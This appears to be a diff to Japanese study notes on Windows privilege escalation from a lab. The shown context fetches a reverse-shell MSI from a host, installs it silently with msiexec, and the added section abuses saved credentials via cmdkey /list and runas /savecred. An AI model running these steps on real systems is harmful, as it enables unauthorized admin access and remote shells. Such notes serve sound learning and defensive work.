@@ -476,7 +476,7 @@ invoke-webrequest http://192.168.128.175/reverse.msi -outfile reverse.msi
 
 #### エクスプロイト
 
-`msiexec.exe` により、`reverse.msi` をインストールていで、リバースシェル獲得。
+`msiexec.exe` により、`reverse.msi` をインストールして、リバースシェル獲得。
 
 - `.msi` とはなにか？
   Windows Installerパッケージで、実行ファイルではない。
@@ -493,3 +493,42 @@ msiexec.exe /quiet /qn /i C:\privesc\reverse.msi
 ```
 
 `reverse.msi` のパスのしては、`./reverse.msi` などのpowershell表記では失敗する。`\` を使用したcmd表記でないと、`msiexec.exe` は理解できない。
+
+### 保存されたパスワードの悪用
+
+`cmdkey /list` は `Windows Credential Manager` に保存された資格情報を一覧表示するコマンドです。                                                                             
+                                                                                             
+何が保存されるか?
+                                                                                          
+- リモートデスクトップ接続時に「資格情報を記憶する」をチェックした認証情報
+- ネットワーク共有へのアクセス時に保存したパスワード
+- `runas /savecred` で保存された認証情報
+- アプリケーションが保存したトークンやパスワード
+
+```ps1
+cmdkey.exe /list
+
+Currently stored credentials:
+
+    Target: WindowsLive:target=virtualapp/didlogical
+    Type: Generic
+    User: 02nfpgrklkitqatu
+    Local machine persistence
+
+    Target: Domain:interactive=WIN-QBA94KB3IOF\admin
+    Type: Domain Password
+    User: WIN-QBA94KB3IOF\admin
+```
+
+保存された資格情報を使って、runas コマンドで管理者として実行できる可能性があります。
+
+```ps1
+runas /savecred /usre:admin whoami
+
+Attempting to start whoami as user "WIN-QBA94KB3IOF\admin" ...
+```
+
+## Tag
+win,priv
+
+
